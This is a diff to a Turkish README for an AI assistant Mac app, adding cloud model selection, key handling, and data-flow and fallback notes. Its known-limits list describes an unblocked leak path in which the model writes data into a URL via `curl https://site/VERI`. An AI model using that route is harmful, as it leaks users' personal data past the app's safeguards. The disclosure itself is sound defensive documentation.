@@ -1,6 +1,7 @@
 # AlterEgo — kullanım
 
-Çıkarım Qwen4 ve oMLX üzerinde, konuşma tanıma yerel Whisper ile çalışır. Web araştırması
+Varsayılan model bu Mac'te çalışan Qwen4'tür (oMLX). İstersen **Model** sayfasından bir bulut modeli seçersin ([Model seçimi](#model-seçimi)).
+Konuşma tanıma her durumda yerel Whisper ile çalışır. Web araştırması
 dış sitelere ve seçilen arama sağlayıcılarına sorgu gönderir. Google araçları ayrı OAuth izni gerektirir.
 [Önceki denetim raporu](DENETIM.md) ilk sürümü kapsar.
 
@@ -42,7 +43,7 @@ Yalnız derlemek için `bin/alterego-ui --derle`, ana pencereyi açmak için `al
 
 **Model kapalıysa** uygulama "Model kapalı" ve **Başlat** düğmesini gösterir.
 
-**Kısayollar:** `⌘N` yeni sohbet, `⌘.` görevi durdur, `⌘1` Bugün, `⌘2` Sohbet, `⌘3` Hafıza, `⌘R` bağlantıyı yenile,
+**Kısayollar:** `⌘N` yeni sohbet, `⌘.` görevi durdur, `⌘1` Bugün, `⌘2` Sohbet, `⌘3` Hafıza, `⌘4` Model, `⌘R` bağlantıyı yenile,
 `⇧Return`/`⌥Return` yeni satır.
 
 **İzinler ve günlük:** ekrandaki işler için AlterEgo'ya **Ekran ve Sistem Ses Kaydı** ile **Erişilebilirlik** izni gerekir.
@@ -70,7 +71,44 @@ ve hareketi azalt ayarlarına uyar. Durumlar renkle birlikte simge ve metinle g�
 Her yanıt boş olmayan `istek` taşır, `onay` olayı ayrıca `soru` taşır. Akış: `basladi` → `durum`/`arac`/`taslak`
 (geçici) → [`onay`] → `sonuc`. Yalnız `sonuc` içindeki `durum` ve `kanit` nihai durumdur. `onay` başlığı ve ayrıntısı
 eksiksiz gösterilmeli, cevapsız onay 120 sn'de reddedilir. Eski kimlikli ve iptal sonrası gelen yanıtlar geçersizdir.
-Girdi satırı en çok 64 KB. Geçmiş son 12 mesajı döndürür. Diğer türler: `hafiza_unut`, `hafiza_guncelle`, `sistem_durumu`.
+Girdi satırı en çok 64 KB. Geçmiş son 12 mesajı döndürür. Diğer türler: `hafiza_unut`, `hafiza_guncelle`, `sistem_durumu`,
+`model_ayar`, `model_listesi`, `model_sec`, `model_anahtar_sil`. Anahtar yalnız `model_sec` ile gelir, hiçbir yanıtta geri gönderilmez.
+
+## Model seçimi
+
+Seçilen model her işi yapar: sohbet, e-posta, takvim, hafıza, dosya, web ve ekran.
+
+1. Kenar çubuğunda **Model** (`⌘4`). Sağlayıcıyı seç, anahtarı yapıştır, listeden model seç (önerilen başta gelir).
+2. **Dene ve kullan**: araç çağrısı, küçük bir sentetik görüntü ve dört riskli eylemden oluşan bir risk sınavı. Kişisel veri göndermez.
+   Yalnız başarılıysa kaydedilir. Geçmezse eski model ve eski anahtar olduğu gibi kalır.
+3. Geri dönmek için **Qwen4'e dön**.
+
+| Sağlayıcı | Not |
+|---|---|
+| OpenRouter | Tek anahtarla yüzlerce model (DeepSeek, Claude, GPT, Gemini…). "Yalnız veri saklamayan şirketler" varsayılan olarak açıktır |
+| DeepSeek, Gemini | Kendi API anahtarın. Veriler o şirketin politikasına tabidir; DeepSeek verileri Çin'de saklar |
+| Ollama, LM Studio | Bu Mac'teki sunucu, anahtar gerekmez, veri dışarı çıkmaz |
+| Özel adres | OpenAI `chat/completions` biçimini konuşan her sunucu. `https` zorunludur (bu Mac hariç). Anahtar o adrese bağlı saklanır |
+
+**Ne nereye gider:** bulut modeli seçiliyken mesajların, okuduğu e-postalar, dosyalar ve ekran görüntüleri o sağlayıcıya gider. Metinlerdeki parola,
+API anahtarı ve kart numarası yer tutucuyla değiştirilir. Ekran görüntüsündeki yazı, IBAN, TC kimlik ve doğrulama kodu **gizlenmez**.
+Anahtar macOS Anahtar Zinciri'nde durur; dosyaya, günlüğe ya da ize yazılmaz.
+
+**Bulut yanıt vermezse** (internet yok, kredi bitti, yoğunluk) görevi Qwen4 tamamlar ve yanıtın altında nedeni yazar. Geçersiz anahtarda yedeğe geçilmez,
+ne yapman gerektiği söylenir. Yedek, Model sayfasından kapatılabilir.
+
+**Ekran:** görüntü okuyamayan ya da risk sınavını geçemeyen modelde ekran işlerini Qwen4 yapar; seçim sırasında yazar.
+
+**Bellek:** bulut modeli seçiliyken Qwen4 açılışta yüklenmez (yaklaşık 22 GB boş kalır). Yedek ya da ekran için gerekince açılır, 10 dakika kullanılmazsa kapanır.
+
+**Harcama:** uygulamada sınır yoktur. Sınırı sağlayıcının sitesinde anahtara koy (OpenRouter: Keys → Credit limit). Bildirilen tutar İzleme panosundaki
+"Harcama"da görünür.
+
+**Terminal:** `alterego model liste [sağlayıcı]`, `alterego model sec <sağlayıcı> [model]`, `alterego model dene`. Anahtar gizli girişle sorulur; komuta yazılmaz.
+`alterego model baslat | durdur | durum` Qwen4'ü yönetir.
+
+**Gerçekten daha iyi mi?** `python tests/karsilastir.py yerel openrouter:deepseek/deepseek-v4.1-flash-1214` aynı 10 sentetik görevi iki modele yaptırır; sonucu kod denetler
+(birkaç sent harcar).
 
 ## Nereden açılır
 
@@ -227,7 +265,7 @@ Kod geri dönüşü OAuth iznini veya kullanıcı verilerini değiştirmez.
 
 ## Bilinen sınırlar
 - Tek ekran: harici monitördeki pencereler görülmez (Freefall tek ekran yakalar).
-- Model kuyruğu tek: ekran görevi sırasında Freefall'ın planlayıcısı, karar modeli ve beyin aynı modeli sırayla
+- Qwen4'te model kuyruğu tek: ekran görevi sırasında Freefall'ın planlayıcısı, karar modeli ve beyin aynı modeli sırayla
   kullanır; ekran görevleri 10–60 sn sürebilir.
 - Uygulama kapsamı dışındaki tam ekran işlerinde AX tablosu yoktur. Küçük hedefler, aynı adlı iki pencere
   ve katmanlı menülerde isabet garantisi yoktur. Görüntü aynı uygulamanın birden çok penceresini içerebilir.
@@ -235,6 +273,8 @@ Kod geri dönüşü OAuth iznini veya kullanıcı verilerini değiştirmez.
   (gözetimsiz testler bu senaryoları "atlandı" diye raporlar).
 - Terminalden arayüz otomasyonunun yakalanması metin ve betik incelemesine dayanır: derlenmiş bir ikili dosyayla
   yapılan otomasyonu göremez (çekirdek erişilebilirlik API'sini engelleyemiyor).
+- Gizlenen bir parola ya da anahtar bulut modeline yer tutucu olarak gider. Model onu yalnız aynı dosyaya geri yazabilir; başka bir yere yazması
+  gereken adımı sana bırakır.
 - Kalan sızdırma yolu: model bir veriyi bilerek bir web adresinin içine yazarsa (ör. `curl https://site/VERI`) bu bir
   GET isteğidir ve engellenmez; parola/anahtar/kart biçimindeki değerler süzülür, düz kişisel metin süzülemez.
 - Onaysız terminal komutu kişisel alanlarda yeni oluşturduğu dosyayı da ikinci kez açıp yazamaz (çekirdek "yeni"
